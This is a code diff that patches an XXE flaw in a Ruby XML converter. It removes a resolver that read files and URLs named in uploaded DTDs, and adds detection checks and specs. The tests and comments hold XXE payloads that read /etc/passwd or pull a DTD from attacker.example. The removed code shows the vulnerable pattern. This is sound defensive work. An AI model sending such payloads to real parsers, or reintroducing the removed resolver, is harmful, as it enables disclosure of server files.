@@ -1,0 +1,238 @@
+diff --git a/app/utils/xml_sax_converter.rb b/app/utils/xml_sax_converter.rb
+index 74d3371..5dc65f2 100644
+--- a/app/utils/xml_sax_converter.rb
++++ b/app/utils/xml_sax_converter.rb
+@@ -3,21 +3,44 @@
+ # The converter accepts XML as a String (or anything that responds to +to_s+)
+ # and returns the root element name together with an ordered list of
+ # element events, using a namespace-aware SAX parser.
++#
++# Security: XML external entity references (XXE, CWE-611) are never
++# resolved. Documents whose DTD declares external entities, that reference
++# an external DTD, or that otherwise contain a SYSTEM/PUBLIC external
++# identifier in a markup declaration are rejected with a ParseError. No
++# file, URL or other resource is ever accessed based on identifiers found
++# inside the submitted document.
+ class XmlSaxConverter
+   class ParseError < StandardError; end
+ 
++  # Matches an external identifier (SYSTEM/PUBLIC) inside a markup
++  # declaration, for example:
++  #
++  #   <!DOCTYPE config SYSTEM "external.dtd">
++  #   <!ENTITY xxe SYSTEM "file:///etc/passwd">
++  #   <!ENTITY % remote PUBLIC "-//E//D" "http://attacker.example/dtd">
++  #   <!NOTATION gif SYSTEM "gifviewer">
++  #
++  # The raw text scan runs before the document is handed to any parser and
++  # also covers external parameter entities, which are not exposed through
++  # Nokogiri's DTD entity list.
++  EXTERNAL_ID_DECLARATION = /<!\s*(?:DOCTYPE|ENTITY|NOTATION)\b[^>]*\b(?:SYSTEM|PUBLIC)\s*(?="|')/i.freeze
++
+   def initialize(xml_string, options = {})
+     @xml = xml_string.to_s
++    # Options are still accepted for backwards compatibility, but external
++    # entities are never resolved, so entity resolution options are ignored.
+     @options = (options || {}).symbolize_keys
+   end
+ 
+   # Returns { root: <root element name>, events: [<Hash>] }.
+   def to_events
+-    resolved = resolve_entities(@xml)
++    validate_document!
++
+     handler = build_handler
+     parser = Nokogiri::XML::SAX::Parser.new(handler)
+     begin
+-      parser.parse(resolved)
++      parser.parse(@xml)
+     rescue Nokogiri::XML::SyntaxError, RuntimeError => e
+       raise ParseError, e.message
+     end
+@@ -26,48 +49,57 @@ class XmlSaxConverter
+     { root: handler.root, events: handler.events }
+   end
+ 
+-  class DefaultEntityResolver
+-    # Reads the external SYSTEM identifier of a DTD entity and returns its content.
+-    def system(system_id)
+-      return '' if system_id.to_s.strip.empty?
+-
+-      if system_id =~ %r{\Ahttps?://}i || system_id =~ URI::DEFAULT_PARSER.make_regexp(%w[http https file ftp])
+-        URI.open(system_id).read
+-      else
+-        File.read(system_id)
+-      end
+-    end
+-  end
+-
+   private
+ 
+-  # Substitutes entity references declared in the DTD into the document body
+-  # so the SAX parser sees plain XML text.
+-  def resolve_entities(xml)
+-    doc = Nokogiri::XML(xml)
++  # Validates the document before it is streamed through the SAX parser:
++  #
++  # * documents containing external identifiers are rejected outright, so
++  #   that no external entity or DTD can ever be resolved (XXE)
++  # * the document must be well formed, otherwise a ParseError is raised
++  #   (same behaviour as the previous validation pass)
++  def validate_document!
++    raise ParseError, 'external entity references are not allowed' if external_id_declared?
++
++    doc = Nokogiri::XML(@xml)
+     unless doc.errors.empty?
+       raise ParseError, doc.errors.first.message
+     end
++
++    reject_external_references!(doc)
++  end
++
++  # Scans the raw markup for SYSTEM/PUBLIC external identifiers.
++  def external_id_declared?
++    raw = @xml.dup.force_encoding(Encoding::UTF_8)
++    EXTERNAL_ID_DECLARATION.match?(raw)
++  rescue ArgumentError
++    # Strings that cannot be treated as UTF-8 (e.g. UTF-16 payloads) are
++    # still covered by the Nokogiri-based checks below.
++    false
++  end
++
++  # Raises a ParseError when the parsed document declares external
++  # entities or references an external DTD subset.
++  def reject_external_references!(doc)
++    raise ParseError, 'external DTD references are not allowed' if doc.external_subset
++
+     subset = doc.internal_subset
+-    return xml unless subset
+-
+-    resolver = @options[:entity_resolver] || DefaultEntityResolver.new
+-    subset.entities.each do |name, entity|
+-      next unless entity.is_a?(Nokogiri::XML::EntityDecl) && entity.external_id.present?
+-      next if @options[:resolve_entities] == false
+-
+-      value =
+-        if resolver.respond_to?(:call)
+-          resolver.call(name)
+-        else
+-          resolver.system(entity.external_id)
+-        end
+-      replacement = value.to_s
+-      xml = xml.gsub("&#{name};", replacement)
++    return unless subset
++
++    subset.entities.each do |_name, entity|
++      next unless entity.is_a?(Nokogiri::XML::EntityDecl)
++      if external_entity?(entity)
++        raise ParseError, 'external entity references are not allowed'
++      end
++    end
++  end
++
++  # An entity declaration is external when it carries a SYSTEM or PUBLIC
++  # identifier, no matter which one Nokogiri exposes for it.
++  def external_entity?(entity)
++    %i[system_id external_id].any? do |attr|
++      entity.respond_to?(attr) && entity.public_send(attr).to_s.strip.present?
+     end
+-    xml
+-  rescue Errno::ENOENT, OpenURI::HTTPError, Errno::EACCES => e
+-    raise ParseError, e.message
+   end
+ 
+   # SAX document handler that records element events in document order.
+@@ -95,4 +127,4 @@ class XmlSaxConverter
+   def build_handler
+     EventCollector.new
+   end
+-end
+\ No newline at end of file
++end
+diff --git a/spec/requests/xml_import_spec.rb b/spec/requests/xml_import_spec.rb
+index 1ca66d3..8c1de3e 100644
+--- a/spec/requests/xml_import_spec.rb
++++ b/spec/requests/xml_import_spec.rb
+@@ -34,4 +34,29 @@ describe 'XmlImport' do
+     expect(response).to have_http_status(:unprocessable_entity)
+     expect(JSON.parse(response.body)).to include('error' => be_a(String))
+   end
++
++  it 'rejects XML that declares external SYSTEM entities without resolving them' do
++    xxe = '<!DOCTYPE root [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><root>&xxe;</root>'
++    post '/xml_import', params: xxe, headers: { 'CONTENT_TYPE' => 'application/xml' }
++
++    expect(response).to have_http_status(:unprocessable_entity)
++    expect(JSON.parse(response.body)).to include('error' => be_a(String))
++    expect(response.body).not_to include('root:')
++  end
++
++  it 'rejects XML that declares external PUBLIC entities without resolving them' do
++    xxe = '<!DOCTYPE root [<!ENTITY xxe PUBLIC "file:///etc/passwd" "http://example.com/dtd">]><root>&xxe;</root>'
++    post '/xml_import', params: xxe, headers: { 'CONTENT_TYPE' => 'application/xml' }
++
++    expect(response).to have_http_status(:unprocessable_entity)
++    expect(JSON.parse(response.body)).to include('error' => be_a(String))
++    expect(response.body).not_to include('root:')
++  end
++
++  it 'rejects XML that references an external DTD' do
++    post '/xml_import', params: '<!DOCTYPE root SYSTEM "http://example.com/evil.dtd"><root/>',
++                        headers: { 'CONTENT_TYPE' => 'application/xml' }
++    expect(response).to have_http_status(:unprocessable_entity)
++    expect(JSON.parse(response.body)).to include('error' => be_a(String))
++  end
+ end
+\ No newline at end of file
+diff --git a/spec/utils/xml_sax_converter_spec.rb b/spec/utils/xml_sax_converter_spec.rb
+index 481c80e..6a2c139 100644
+--- a/spec/utils/xml_sax_converter_spec.rb
++++ b/spec/utils/xml_sax_converter_spec.rb
+@@ -48,4 +48,46 @@ describe XmlSaxConverter do
+     expect(result[:events]).to be_an(Array)
+     expect(result[:events].map { |e| e[:name] }).to eq(%w[root child])
+   end
++
++  describe 'external entities (XXE)' do
++    it 'rejects documents that declare external SYSTEM entities without resolving them' do
++      xxe = '<!DOCTYPE root [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><root>&xxe;</root>'
++
++      expect(File).not_to receive(:read)
++      expect(URI).not_to receive(:open)
++
++      expect {
++        XmlSaxConverter.new(xxe, {}).to_events
++      }.to raise_error(XmlSaxConverter::ParseError, /external entity/i)
++    end
++
++    it 'rejects documents that declare external PUBLIC entities without resolving them' do
++      xxe = '<!DOCTYPE root [<!ENTITY xxe PUBLIC "file:///etc/passwd" "http://example.com/dtd">]><root>&xxe;</root>'
++
++      expect(File).not_to receive(:read)
++      expect(URI).not_to receive(:open)
++
++      expect {
++        XmlSaxConverter.new(xxe, {}).to_events
++      }.to raise_error(XmlSaxConverter::ParseError, /external entity/i)
++    end
++
++    it 'rejects external DTD subsets and external parameter entities' do
++      expect {
++        XmlSaxConverter.new('<!DOCTYPE root SYSTEM "http://example.com/evil.dtd"><root/>', {}).to_events
++      }.to raise_error(XmlSaxConverter::ParseError, /external/i)
++
++      expect {
++        XmlSaxConverter.new('<!DOCTYPE root [<!ENTITY % remote SYSTEM "http://example.com/evil.dtd">]><root/>', {}).to_events
++      }.to raise_error(XmlSaxConverter::ParseError, /external/i)
++    end
++
++    it 'still converts documents that only declare internal entities' do
++      dtd_xml = '<!DOCTYPE root [<!ENTITY greeting "hi">]><root>&greeting;</root>'
++      result = XmlSaxConverter.new(dtd_xml, {}).to_events
++      expect(result[:root]).to eq('root')
++      expect(result[:events]).to be_an(Array)
++      expect(result[:events].first[:name]).to eq('root')
++    end
++  end
+ end
+\ No newline at end of file
